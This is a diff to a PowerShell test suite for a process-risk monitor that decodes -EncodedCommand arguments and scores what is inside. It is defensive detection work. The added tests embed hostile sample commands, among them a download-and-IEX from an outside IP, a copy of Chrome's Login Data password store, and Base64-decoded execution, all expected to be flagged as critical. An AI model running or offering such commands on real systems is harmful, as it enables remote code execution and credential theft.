@@ -362,9 +362,55 @@ Check 'watchdog started by powershell is not ours' (-not (Test-CgOwnTaskProcess 
 Check 'other script in scripts\ is not ours' (-not (Test-CgOwnTaskProcess 'powershell.exe' ($wd -replace 'Watchdog', 'Evil') 'svchost.exe'))
 $own = Measure-CgProcessRisk ([PSCustomObject]@{ Id = 9; Name = 'powershell.exe'; Path = ''; CommandLine = $wd; ParentName = 'svchost.exe'; ParentPath = ''; Ancestors = @(); Risk = 0; Reasons = @() })
 Check 'own watchdog scores 0' ($own.Risk -eq 0) "$($own.Risk) $($own.Reasons -join '; ')"
-$blind = Measure-CgProcessRisk ([PSCustomObject]@{ Id = 9; Name = 'x.exe'; Path = ''; CommandLine = ''; ParentName = 'svchost.exe'; ParentPath = ''; Ancestors = @(); Risk = 0; Reasons = @() })
+$blind = Measure-CgProcessRisk ([PSCustomObject]@{ Id = $PID; Name = 'x.exe'; Path = ''; CommandLine = ''; ParentName = 'svchost.exe'; ParentPath = ''; Ancestors = @(); Risk = 0; Reasons = @() })
 if (Test-CgAdmin) { Check 'empty path with rights: hides image' (@($blind.Reasons | Where-Object { $_ -like '*скрывает образ*' }).Count -eq 1) }
 else { Check 'empty path without rights: not "hides image"' (-not @($blind.Reasons | Where-Object { $_ -like '*скрывает образ*' }).Count) ($blind.Reasons -join '; ') }
+$ended = Measure-CgProcessRisk ([PSCustomObject]@{ Id = 2147483000; Name = 'x.exe'; Path = ''; CommandLine = ''; ParentName = 'node.exe'; ParentPath = ''; Ancestors = @(); Risk = 0; Reasons = @() })
+Check 'ended process: "path unknown", not "hides image"' ((($ended.Reasons -join ';') -like '*завершился*') -and -not (($ended.Reasons -join ';') -like '*скрывает образ*')) ($ended.Reasons -join '; ')
+
+'--- PowerShell -EncodedCommand is judged by what is inside (4.1.1)'
+function Enc([string]$s) { [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($s)) }
+function PsRisk([string]$Script, [string]$Pre = '-NoProfile -NonInteractive -ExecutionPolicy Bypass', [string]$Sw = '-EncodedCommand') {
+    $p = [PSCustomObject]@{ Id = 2147483000; Name = 'powershell.exe'; Path = ''; CommandLine = "powershell.exe $Pre $Sw $(Enc $Script)"; ParentName = 'node.exe'; ParentPath = ''; Ancestors = @(); Risk = 0; Reasons = @() }
+    $p = Measure-CgProcessRisk $p
+    [PSCustomObject]@{ Risk = $p.Risk; Level = (Get-CgRiskLevel $p.Risk); Why = ($p.Reasons -join '; ') }
+}
+# дословно команда из тревоги 05.12.2026: студийный сервер на Node ищет свои процессы
+$studio = @'
+$ErrorActionPreference = 'SilentlyContinue'
+[Console]::OutputEncoding = [System.Text.Encoding]::UTF8
+$root = 'C:\GameDev'
+$alt = $root.Replace('\', '/')
+$items = @(Get-CimInstance Win32_Process | Where-Object {
+  ($_.ExecutablePath -and $_.ExecutablePath.StartsWith($root + '\', [StringComparison]::OrdinalIgnoreCase)) -or
+  ($_.CommandLine -and (($_.CommandLine.IndexOf($root, [StringComparison]::OrdinalIgnoreCase) -ge 0) -or ($_.CommandLine.IndexOf($alt, [StringComparison]::OrdinalIgnoreCase) -ge 0)))
+} | ForEach-Object {
+  [pscustomobject]@{ pid = $_.ProcessId; ppid = $_.ParentProcessId; name = $_.Name; exe = $_.ExecutablePath; cmd = $_.CommandLine; created = if ($_.CreationDate) { $_.CreationDate.ToString('o') } else { $null } }
+})
+ConvertTo-Json -InputObject $items -Compress -Depth 3
+'@
+Check 'decoded back to the same text' ((Get-CgEncodedCommand "powershell -enc $(Enc 'Get-Date')") -eq 'Get-Date')
+Check 'short switch -ec and /e decode too' (((Get-CgEncodedCommand "powershell -ec $(Enc 'Get-Date')") -eq 'Get-Date') -and ((Get-CgEncodedCommand "powershell /e $(Enc 'Get-Date')") -eq 'Get-Date'))
+Check '-ExecutionPolicy is not -EncodedCommand' ($null -eq (Get-CgEncodedCommand 'powershell -ex bypass -file a.ps1'))
+$r = PsRisk $studio
+Check 'studio process list: not an alarm' ($r.Level -in @('OK', 'NOTE')) "$($r.Risk) $($r.Why)"
+Check 'studio process list: says it only reads' ($r.Why -like '*только чтение: Get-CimInstance, Where-Object, ForEach-Object, ConvertTo-Json*') $r.Why
+$r = PsRisk "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a')"
+Check 'encoded download+IEX: CRIT with both reasons' ($r.Level -eq 'CRIT' -and $r.Why -like '*скачивание*' -and $r.Why -like '*IEX*') "$($r.Risk) $($r.Why)"
+$r = PsRisk 'Copy-Item "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data" $env:TEMP\x'
+Check 'encoded copy of Login Data: CRIT, names the password base' ($r.Level -eq 'CRIT' -and $r.Why -like '*базам паролей*') "$($r.Risk) $($r.Why)"
+$r = PsRisk 'Get-Process chrome | % Kill'
+Check 'encoded "% Kill" is not read-only' ($r.Why -notlike '*только чтение*' -and $r.Level -eq 'CRIT') "$($r.Risk) $($r.Why)"
+$r = PsRisk 'Get-Date > C:\x.txt'
+Check 'encoded write to a file is not read-only' ($r.Why -notlike '*только чтение*') $r.Why
+$r = PsRisk '& ([scriptblock]::Create("Get-Date"))'
+Check 'encoded scriptblock call is not read-only' ($r.Why -notlike '*только чтение*') $r.Why
+$r = PsRisk '$c = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String([Console]::In.ReadToEnd())); [Management.Automation.Language.Parser]::ParseInput($c, [ref]$null, [ref]$null)'
+Check 'Base64 read and parsed (Claude Code helper): no "another layer"' ($r.Why -notlike '*ещё один слой*') "$($r.Risk) $($r.Why)"
+$r = PsRisk 'IEX ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($p)))'
+Check 'Base64 decoded and executed: "another layer"' ($r.Why -like '*ещё один слой*' -and $r.Level -eq 'CRIT') "$($r.Risk) $($r.Why)"
+$r = PsRisk 'Get-Date' '-nop -w hidden'
+Check 'hidden window still counts on its own' ($r.Why -like '*скрытое окно*') $r.Why
 
 '--- audit: key folder rule and transient gaps (3.4)'
 $kr = New-CgKeyFolderRule
